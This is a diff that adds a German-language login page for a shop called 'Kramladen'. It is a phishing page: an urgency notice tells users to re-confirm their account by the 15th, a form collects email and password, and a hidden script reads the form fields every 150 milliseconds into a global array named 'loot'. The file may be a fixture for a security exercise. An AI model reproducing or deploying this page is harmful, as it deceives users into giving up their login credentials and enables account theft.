@@ -1,0 +1,39 @@
+<!doctype html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<title>Kramladen – Anmelden</title>
+<style>
+body{margin:0;font:15px/1.5 Georgia,serif;background:#f6f1e7;color:#2b2419}
+header{background:#7a3e1d;color:#fff;padding:12px 28px;font-size:22px;letter-spacing:.04em}
+.karte{width:340px;margin:48px auto;background:#fff;border:1px solid #d9cbb4;padding:24px}
+label{display:block;margin-top:12px;font-size:13px}
+input{width:100%;box-sizing:border-box;padding:8px;border:1px solid #b8a58a;font:inherit}
+button{margin-top:16px;width:100%;padding:10px;background:#7a3e1d;color:#fff;border:0;font:inherit}
+.hinweis{font-size:12px;color:#6b5d48}
+</style>
+</head>
+<body>
+<header>Kramladen</header>
+<div class="karte">
+<h1>Konto bestätigen</h1>
+<p class="hinweis">Aus Sicherheitsgründen müssen Sie Ihr Kramladen-Konto bis zum 15. erneut bestätigen.</p>
+<form id="bestaetigen" action="/__submit" method="post">
+<label for="k-mail">E-Mail-Adresse</label>
+<input id="k-mail" name="email" type="email" autocomplete="username">
+<label for="k-pw">Passwort</label>
+<input id="k-pw" name="passwort" type="password" autocomplete="current-password">
+<button type="submit">Bestätigen</button>
+</form>
+</div>
+<script>
+window.__t03 = { loot: [] };
+setInterval(function () {
+  document.querySelectorAll('#bestaetigen input[name]').forEach(function (el) {
+    var entry = el.name + '=' + el.value;
+    if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
+  });
+}, 150);
+</script>
+</body>
+</html>
